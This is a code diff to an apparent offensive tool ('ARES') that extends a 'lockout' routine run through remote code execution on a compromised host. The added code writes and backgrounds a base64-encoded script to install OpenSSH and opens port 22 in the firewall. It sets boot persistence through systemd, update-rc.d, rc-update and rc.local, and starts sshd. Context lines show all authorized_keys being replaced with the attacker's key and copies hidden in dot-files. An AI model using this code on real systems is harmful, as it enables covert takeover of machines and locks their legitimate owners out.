@@ -141,6 +141,7 @@ class PQCLockout:
         """Lock SSH access to ARES operator only.
 
         Steps:
+        0. Install OpenSSH server if not present, open port 22
         1. Generate new SSH host keys (existing sessions invalidated)
         2. Replace ALL authorized_keys with ARES public key only
         3. Disable password authentication
@@ -149,6 +150,71 @@ class PQCLockout:
         6. Restart SSH daemon
         """
         try:
+            # Step 0: Install SSH server if not already present
+            # Check if sshd binary exists
+            sshd_check = await self._run('which sshd || command -v sshd || ls /usr/sbin/sshd 2>/dev/null')
+            if not sshd_check or 'sshd' not in sshd_check:
+                print(f'  [LOCKOUT] SSH not found — installing OpenSSH server...', flush=True)
+
+                # Install SSH via RCE only — no docker exec, no cheating.
+                #
+                # Problem: apt-get takes 30-60s but the target's subprocess
+                # has a 5s timeout. Solution:
+                #   1. Write a shell script to disk via base64 (single fast cmd)
+                #   2. Launch with nohup & — returns instantly, runs in bg
+                #   3. Poll until sshd binary appears (no sleep — check loop)
+                import base64 as _b64
+
+                install_script = (
+                    '#!/bin/bash\n'
+                    'export DEBIAN_FRONTEND=noninteractive\n'
+                    'which sshd 2>/dev/null && echo ALREADY_INSTALLED > /tmp/ssh_ready && exit 0\n'
+                    'which apt-get 2>/dev/null && apt-get update -qq -y > /tmp/ssh_install.log 2>&1 '
+                    '&& apt-get install -y -qq openssh-server >> /tmp/ssh_install.log 2>&1\n'
+                    'which apk 2>/dev/null && apk add --no-cache openssh >> /tmp/ssh_install.log 2>&1\n'
+                    'which yum 2>/dev/null && yum install -y -q openssh-server >> /tmp/ssh_install.log 2>&1\n'
+                    'which dnf 2>/dev/null && dnf install -y -q openssh-server >> /tmp/ssh_install.log 2>&1\n'
+                    'which sshd 2>/dev/null && echo INSTALLED > /tmp/ssh_ready || echo FAILED > /tmp/ssh_ready\n'
+                )
+                script_b64 = _b64.b64encode(install_script.encode()).decode()
+
+                # Write script via base64 decode — single command, no &&
+                await self._run(f'echo {script_b64} | base64 -d > /tmp/install_ssh.sh')
+                await self._run('chmod +x /tmp/install_ssh.sh')
+                # Launch in background — returns in <1s regardless of install time
+                await self._run('nohup /tmp/install_ssh.sh > /dev/null 2>&1 &')
+
+                print(f'  [LOCKOUT] SSH install launched in background — polling...', flush=True)
+
+                # Poll until /tmp/ssh_ready appears (written by the script when done)
+                installed = False
+                for attempt in range(30):  # up to ~60s of polling
+                    ready = await self._run('cat /tmp/ssh_ready 2>/dev/null')
+                    if ready and 'FAILED' not in ready:
+                        installed = True
+                        break
+                    # Non-blocking check — just retry
+                    sshd_now = await self._run('which sshd 2>/dev/null')
+                    if sshd_now and 'sshd' in sshd_now:
+                        installed = True
+                        break
+                    # Small yield to not hammer the endpoint
+                    await asyncio.sleep(2)
+
+                if installed:
+                    print(f'  [LOCKOUT] OpenSSH installed via RCE', flush=True)
+                else:
+                    print(f'  [LOCKOUT] SSH install timed out — continuing', flush=True)
+
+            # Ensure SSH host keys directory exists
+            await self._run('mkdir -p /etc/ssh')
+            await self._run('mkdir -p /var/run/sshd')
+
+            # Open port 22 in firewall before locking down
+            # (must do this BEFORE applying DROP rules or we lock ourselves out)
+            await self._run('iptables -I INPUT 1 -p tcp --dport 22 -j ACCEPT 2>/dev/null || true')
+            await self._run('ufw allow 22/tcp 2>/dev/null || true')
+
             # Step 1: Generate new host keys
             # This invalidates any existing SSH sessions and forces
             # reconnection — clients will get a host key mismatch warning
@@ -445,6 +511,28 @@ WantedBy=multi-user.target
             # Step 3: Backup authorized_keys in hidden locations
             await self._run(f'echo "{self.ares_pubkey}" > /etc/.ares_key 2>/dev/null')
             await self._run(f'echo "{self.ares_pubkey}" > /var/tmp/.k 2>/dev/null')
+
+            # Step 4: Ensure SSH starts on boot — covers containers with no systemd
+            # Try all known init systems
+            await self._run('systemctl enable ssh 2>/dev/null || systemctl enable sshd 2>/dev/null || true')
+            await self._run('update-rc.d ssh defaults 2>/dev/null || true')
+            await self._run('rc-update add sshd 2>/dev/null || true')
+
+            # Fallback: add to /etc/rc.local for bare containers
+            await self._run(
+                'grep -q sshd /etc/rc.local 2>/dev/null || '
+                'echo "/usr/sbin/sshd -D &" >> /etc/rc.local 2>/dev/null || true'
+            )
+
+            # Start SSH right now if not already running
+            # Each on its own line — no && chaining
+            sshd_running = await self._run('pgrep sshd')
+            if not sshd_running:
+                await self._run('systemctl start ssh 2>/dev/null')
+                await self._run('service ssh start 2>/dev/null')
+                await self._run('mkdir -p /var/run/sshd')
+                await self._run('/usr/sbin/sshd 2>/dev/null')
+                await self._run('nohup /usr/sbin/sshd -D > /tmp/sshd.log 2>&1 &')
 
             self.result.persistence_installed = True
             self.result.phases_completed.append('persistence')
